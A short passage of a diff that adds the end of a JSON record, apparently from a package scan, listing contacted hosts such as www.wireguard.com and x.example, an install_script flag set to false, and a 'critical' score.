+    "www.wireguard.com",
+    "x.example",
+    "x.test"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
